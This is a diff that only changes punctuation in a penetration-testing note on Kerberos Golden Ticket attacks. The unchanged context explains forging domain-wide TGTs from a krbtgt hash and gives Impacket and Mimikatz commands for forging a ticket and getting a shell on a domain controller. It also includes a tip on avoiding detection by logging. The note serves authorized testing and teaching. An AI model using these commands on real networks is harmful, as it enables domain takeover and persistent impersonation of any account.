@@ -1,6 +1,6 @@
 ---
 title: "Golden Ticket"
-description: "Forging a domain-wide TGT with the krbtgt key — total, persistent impersonation of any account in the domain."
+description: "Forging a domain-wide TGT with the krbtgt key: total, persistent impersonation of any account in the domain."
 category_label: "Technique"
 ---
 
@@ -15,8 +15,8 @@ persistence mechanism. For authorized testing only.
 The KDC signs every TGT with the krbtgt account's hash. If you own that hash, you
 can mint your own TGTs offline with arbitrary group membership (e.g. Domain Admins)
 and the KDC will honour them. Unlike a
-[Silver Ticket]({{ '/notes/silver-ticket/' | relative_url }}) — scoped to one
-service on one host — a Golden Ticket is good everywhere.
+[Silver Ticket]({{ '/notes/silver-ticket/' | relative_url }}): scoped to one
+service on one host: a Golden Ticket is good everywhere.
 
 ## Requirements
 
@@ -26,7 +26,7 @@ service on one host — a Golden Ticket is good everywhere.
 - Target domain name
 - A username to impersonate (often `Administrator`)
 
-## Forge it (Linux — Impacket)
+## Forge it (Linux: Impacket)
 
 ```bash
 impacket-ticketer -nthash <krbtgt-NT> -domain-sid <SID> -domain <DOMAIN> Administrator
@@ -36,7 +36,7 @@ export KRB5CCNAME=$(pwd)/Administrator.ccache
 impacket-psexec -k -no-pass <DOMAIN>/Administrator@<dc-fqdn>
 ```
 
-## Forge it (Windows — Mimikatz)
+## Forge it (Windows: Mimikatz)
 
 ```txt
 kerberos::golden /user:Administrator /domain:<DOMAIN> /sid:<SID> /krbtgt:<krbtgt-NT> /ptt
@@ -46,6 +46,6 @@ kerberos::golden /user:Administrator /domain:<DOMAIN> /sid:<SID> /krbtgt:<krbtgt
 
 - **Golden vs Silver:** Golden needs the *krbtgt* key and works domain-wide (forged
   TGT); Silver needs a *service account* key and works for one service (forged TGS).
-- Prefer the AES key over the RC4/NT hash — RC4 tickets stand out in modern logging.
+- Prefer the AES key over the RC4/NT hash: RC4 tickets stand out in modern logging.
 - As persistence it survives user password resets. The only real remediation is
   rotating the krbtgt password **twice**, so defenders who know will do exactly that.
